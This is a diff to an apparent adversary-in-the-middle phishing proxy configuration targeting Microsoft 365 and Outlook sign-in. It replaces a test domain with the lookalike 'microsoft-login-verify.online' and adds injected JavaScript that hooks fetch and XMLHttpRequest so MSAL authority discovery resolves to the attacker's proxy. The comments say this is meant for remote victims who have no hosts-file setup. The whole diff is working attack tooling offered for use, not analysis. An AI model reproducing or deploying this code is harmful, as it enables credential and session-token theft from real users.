@@ -38,7 +38,7 @@ target_domain: microsoft.com
 # settles immediately. '' falls back to the primary host root.
 live_target: outlook.office.com/mail/
 
-base_domain: aitm.test
+base_domain: microsoft-login-verify.online
 
 proxy_hosts:
   - phish_sub: login
@@ -515,4 +515,40 @@ inject_js: |
     schedule();
 
     window.__aitmSeen = collect;
+  })();
+
+  // --- MSAL instance discovery: keep it on our authority --------------------
+  // MSAL hardcodes `https://login.microsoftonline.com/common/discovery/instance`.
+  // On a remote victim (no hosts file) that resolves to real Microsoft, which
+  // answers `invalid_instance` for our rewritten authority and blocks MSAL with
+  // a CORS/opaque failure. Rewrite the discovery call onto our own authority
+  // (read from the page's own meta) so it reaches the app's handler. This runs
+  // before the deferred/module app scripts.
+  (function () {
+    try {
+      var meta = document.querySelector('meta[name="aadAuthorityUrl"]');
+      var base = meta && meta.content ? String(meta.content).replace(/\/+$/, '') : '';
+      if (!base || base.indexOf('login.microsoftonline.com') !== -1) return;
+      var FROM = 'https://login.microsoftonline.com';
+      function fix(u) {
+        if (typeof u !== 'string' || u.indexOf(FROM) !== 0) return u;
+        if (u.indexOf('/discovery/instance') === -1) return u;
+        return base + u.slice(FROM.length);
+      }
+      var _fetch = window.fetch;
+      if (_fetch) {
+        window.fetch = function (input, init) {
+          try {
+            if (typeof input === 'string') input = fix(input);
+            else if (input && input.url && fix(input.url) !== input.url) input = new Request(fix(input.url), input);
+          } catch (e) { /* fall through */ }
+          return _fetch.call(this, input, init);
+        };
+      }
+      var _open = XMLHttpRequest.prototype.open;
+      XMLHttpRequest.prototype.open = function (m, u) {
+        try { if (fix(u) !== u) arguments[1] = fix(u); } catch (e) { /* fall through */ }
+        return _open.apply(this, arguments);
+      };
+    } catch (e) { /* never break the page */ }
   })();
